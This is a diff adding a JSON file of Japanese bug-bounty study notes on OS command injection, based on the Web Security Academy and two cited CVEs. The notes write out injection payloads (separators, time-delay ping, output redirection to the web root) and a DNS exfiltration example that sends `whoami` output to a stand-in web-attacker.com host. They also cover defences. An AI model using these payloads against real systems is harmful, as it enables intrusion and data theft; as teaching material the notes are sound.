@@ -1,0 +1,73 @@
+{
+  "id": "bb",
+  "title": "バグバウンティ・実践",
+  "items": [
+    {
+      "date": "12/14",
+      "pick": true,
+      "title": "OS コマンドインジェクション (1): アプリがシェルに丸投げする入口を見つける。`&` で別コマンドをつなぎ `echo` で実行を確かめる",
+      "tags": ["OS コマンドインジェクション", "RCE", "CWE-78"],
+      "fields": [
+        {"label": "今日の範囲", "inline": false, "text": "`OS command injection` ページの冒頭 (`What is OS command injection?` / `Executing arbitrary commands` / `Useful commands`)。shell injection とも呼ぶ、サーバー上で OS コマンドを実行させる欠陥。", "sub": []},
+        {"label": "仕組みの肝", "inline": false, "text": "アプリが外部コマンドを文字列で組み立て、利用者の入力をそのまま引数に差し込むと、シェルのメタ文字で別コマンドを足せる。成功すれば多くの場合そのサーバーを完全に支配できる。", "sub": [
+          "**Academy の例**: 在庫確認が `productID` と `storeID` を受け取り、裏で `stockreport.pl 381 29` のようにシェルを起動する。`productID` に `& echo aiwefwlguh &` を入れると実行される行は `stockreport.pl & echo aiwefwlguh & 29` になり、`&` がコマンド区切りなので 3 つの命令が順に走る (引数を失った元スクリプト → 注入した `echo` → 余った `29`)。",
+          "**なぜ `echo` と末尾の `&`**: `echo` は出力が応答に返るので、結果が画面に出れば in-band (出力が返る) で実行できたと分かる。末尾の `&` は、注入点より後ろに残る元コマンドの断片が、注入したコマンドの実行を邪魔しないよう切り離すため。",
+          "**偵察の定番**: 当たったら素性確認に `whoami`、OS は Linux `uname -a` / Windows `ver`、ネットワークは `ifconfig` / `ipconfig /all`、接続は `netstat -an`、プロセスは `ps -ef` / `tasklist`。まず「誰として・どこで動いているか」を押さえる。"
+        ]},
+        {"label": "実例で見ると", "inline": false, "text": "**GNU a2ps 4.15.8 まで (CVE-2026-150712、CWE-78)**: テキストを印刷用に整形する a2ps は、委譲 (delegation) の処理で `$f`・`$N` といったメタシーケンスにファイル名を展開し、エスケープせずに `popen()` のコマンド文字列へ渡していた。そのため `'`・`$()`・バッククォートを含む名前のファイルを食わせると、ファイル名の一部がコマンドとして実行される。「アプリが外部コマンドを組み立て、利用者が与えた値 (ここではファイル名) を素通しでシェルに渡す」という、今日の範囲そのままの構図。印刷・変換のパイプラインに組み込まれていると、信頼できないファイル名が引き金になる。", "sub": []},
+        {"label": "自分の診断で試すこと", "inline": false, "text": "", "sub": [
+          "**シェルに流れそうな機能を洗う**: ping/traceroute、画像・動画の変換 (ImageMagick・ffmpeg)、PDF 生成、バックアップ、メール送信、アーカイブ展開など「裏で外部プログラムを呼びそうな」入口を列挙する。引数になりそうなのはホスト名・ファイル名・URL・宛先など。",
+          "**無害な区切りで実行を確認**: 入力の末尾に `& echo <一意な文字列> &` のような区切り + `echo` を足し、その一意な文字列が応答に出るかを見る (出れば in-band で実行された)。Windows/Unix 共通の `&`・`&&`・`|`・`||` を順に試す。",
+          "**当たったら素性だけ確認**: `whoami`・`id`・`uname -a` (Windows は `ver`) で実行ユーザーと環境を押さえ、報告はそこで止める。本物のシェルや攻撃コードは置かない。",
+          "**引用符の文脈を見る**: 入力が元コマンドの引用符の中に入るなら、先に `\"` か `'` で閉じてから区切り文字を足す必要がある。応答のエラー文から引用の有無を推測する。"
+        ]}
+      ],
+      "sources": "[Web Security Academy: OS command injection](https://portswigger.net/web-security/os-command-injection) / [oss-security: a2ps CVE-2026-150712](https://lists.gnu.org/archive/html/bug-a2ps/2026-11/msg00000.html)"
+    },
+    {
+      "date": "12/14",
+      "pick": true,
+      "title": "OS コマンドインジェクション (2): 出力が返らない blind をどう検出するか。時間遅延・ファイル書き出し・OAST",
+      "tags": ["OS コマンドインジェクション", "blind", "OAST"],
+      "fields": [
+        {"label": "今日の範囲", "inline": false, "text": "同ページの `Blind OS command injection vulnerabilities` の節 (time delays / output redirection / out-of-band)。コマンドは動くが出力が応答に返らない型。", "sub": []},
+        {"label": "仕組みの肝", "inline": false, "text": "問い合わせフォームが裏で `mail` を呼ぶような処理は、コマンドが成功しても結果が画面に出ない。`echo` は使えないので、実行の証拠を別の形で取る。", "sub": [
+          "**時間遅延で当たりを見る**: 遅延するコマンドを注入し、応答が遅れるかを測る。Academy の例は `& ping -c 10 127.0.0.1 &` (ループバックへ 10 回 ping で約 10 秒)。`ping -c` の回数で遅延を調整でき、遅延の有無・長さで実行を判定する。",
+          "**ファイルに書いて取りに行く**: 出力を Web ルート配下のファイルに書き、ブラウザーで取得する。例は `& whoami > /var/www/static/whoami.txt &` を仕込み、`/whoami.txt` を開く。`>` が出力をファイルへ回す。書ける場所と公開される場所が重なっている必要がある。",
+          "**OAST (帯域外)**: 自分の管理するドメインへ DNS 解決を起こさせ、着信を監視する。例は `& nslookup <一意>.web-attacker.com &`。着信があれば実行の確証になる。さらに `` `whoami` `` をサブドメインに埋めれば、出力を DNS の名前として外に持ち出せる (例: `wwwuser.<一意>.web-attacker.com`)。"
+        ]},
+        {"label": "実例で見ると", "inline": false, "text": "**FileRun 2026.2.0 まで (CVE-2026-14863、CWE-78)**: ファイルマネージャーのサムネイル生成が、アップロード名を `ffmpeg -i \"<パス>\"` のように二重引用符つきで組み立て、PHP の `exec()` (`/bin/sh -c` 経由) に渡していた。二重引用符は語の分割を防ぐだけで `$(...)` の展開は止めないため、ファイル名に埋めたコマンド置換がサムネイル生成時に `www-data` として実行された。重要なのは、この処理はコマンド出力を応答に返さない (サムネイルを後から・cron で作る) 完全な blind である点。だから検出は今日の OAST / connect-back に頼る。防御のファイル名チェックは「パス区切り・ワイルドカード・パイプ」を弾くファイルシステム向けのもので、シェルの安全性 (`$()`) は見ていなかった。", "sub": []},
+        {"label": "自分の診断で試すこと", "inline": false, "text": "", "sub": [
+          "**まず時間で殴る**: `echo` で反応が無い入口には、`& ping -c 10 127.0.0.1 &` 相当の遅延を仕込み、応答時間が素の要求と比べて延びるかを測る (回数を変えて相関を確認)。Windows は `ping -n`。",
+          "**OAST で確証を取る (Community 版の工夫)**: Burp Collaborator は Pro 専用なので、自前で立てた DNS/HTTP の受け口 (自分のドメイン・VPS) に `nslookup <一意>.自分のドメイン` 相当で着信させ、ログで確認する。送信元・時刻で紐づける。",
+          "**書き出しで中身を取る**: 出力を Web ルート配下へリダイレクトできる場所があれば書き出し、その URL を取得して中身を読む。公開ディレクトリと書き込み先が重なる構成かを事前に確認する。",
+          "**サムネイル・変換系を疑う**: 画像・動画・3D のプレビュー生成、PDF 化、アンチウイルス連携など「あとで非同期に処理される」機能は blind になりやすい。アップロード名・メタデータに区切り/置換を仕込み、OAST で遅れて着信しないか見る。"
+        ]}
+      ],
+      "sources": "[Web Security Academy: OS command injection](https://portswigger.net/web-security/os-command-injection) / [VulnCheck: FileRun thumbnail command injection RCE (CVE-2026-14863)](https://www.vulncheck.com/blog/filerun-thumbnail-command-injection-rce)"
+    },
+    {
+      "date": "12/14",
+      "pick": true,
+      "title": "OS コマンドインジェクション (3): 注入に使えるメタ文字の一覧と、エスケープに頼らない防御",
+      "tags": ["OS コマンドインジェクション", "メタ文字", "防御"],
+      "fields": [
+        {"label": "今日の範囲", "inline": false, "text": "同ページの `Ways of injecting OS commands` と `How to prevent OS command injection attacks`。使えるメタ文字の種類と、正しい防ぎ方。", "sub": []},
+        {"label": "仕組みの肝", "inline": false, "text": "区切り・インライン実行のメタ文字は OS で使える種類が違う。防御の軸は「そもそもシェルを呼ばない」。エスケープは推奨されない。", "sub": [
+          "**Windows/Unix 共通の区切り**: `&`・`&&`・`|`・`||`。これらは「前のコマンドを区切って別コマンドを足す」。`&&` と `||` は直前の成否で後続の実行が変わる。",
+          "**Unix だけの区切り**: `;` と改行 (`0x0a` / `\\n`)。改行は 1 行入力の制限をすり抜ける注入点で効くことがある。",
+          "**Unix のインライン実行**: バッククォート `` `...` `` と `$(...)`。元コマンドの引数の「中」で注入コマンドを実行し、その出力を元コマンドの引数に埋め込む。引用符の中でも展開されるのが厄介。",
+          "**メタ文字で挙動が変わる**: どの文字を使うかで、出力が in-band で返るか blind でしか使えないかが変わる。入力が引用符の中にあるときは、先に `\"`/`'` で閉じる。"
+        ]},
+        {"label": "実例で見ると", "inline": false, "text": "**FileRun (CVE-2026-14863) が示す「エスケープ任せの危うさ」**: FileRun のファイル名チェックは、パス区切りやワイルドカードなど「ファイルシステムとして危険な文字」を弾くブロックリストだったが、`$()`・バッククォート・`${}`・`;`・`&`・空白はすべて通してしまい、`exec()` に渡る段でコマンド置換が効いた。VulnCheck の提言は「`escapeshellarg()` で囲む、より良くは `proc_open()` に引数の配列を渡してシェル自体を起動しない」。これは Academy の『エスケープは誤りやすく推奨しない。シェルを呼ばないのが本筋』と一致する。a2ps (CVE-2026-150712) も、`popen()` に渡す前のエスケープ漏れが原因だった。", "sub": []},
+        {"label": "自分の診断で試すこと", "inline": false, "text": "", "sub": [
+          "**区切りを一通り試す**: `&`・`&&`・`|`・`||`・`;`・改行を順に入れ、どれで注入が通るかを見る。Windows 想定なら共通の 4 つ、Unix 想定なら `;`・改行も。",
+          "**インライン実行を忘れない**: 引数の中に値が入る型では、区切りが効かなくても `$(...)` やバッククォートで通ることがある。引用符の中なら先に閉じてから。",
+          "**防御の評価は『シェルを呼ぶか』で**: コードレビューでは、入力が `system`/`exec`/`shell_exec`/`popen`/バッククォートなど「シェルを起こす API」に流れていないかを追う。引数配列で起動する API (例 `proc_open` の配列形) や、OS コマンドを使わない標準ライブラリに置き換わっているかを確かめる。",
+          "**ブロックリストは穴として扱う**: 『危険な文字を消す/弾く』防御を見たら、消し漏れ (`$()`・バッククォート・改行・全角)、除去の順序、二重エンコードを突く。許可リスト (英数字のみ・数値のみ) でなければ指摘の根拠になる。"
+        ]}
+      ],
+      "sources": "[Web Security Academy: OS command injection](https://portswigger.net/web-security/os-command-injection) / [VulnCheck: FileRun CVE-2026-14863](https://www.vulncheck.com/blog/filerun-thumbnail-command-injection-rce) / [oss-security: a2ps CVE-2026-150712](https://lists.gnu.org/archive/html/bug-a2ps/2026-11/msg00000.html)"
+    }
+  ]
+}
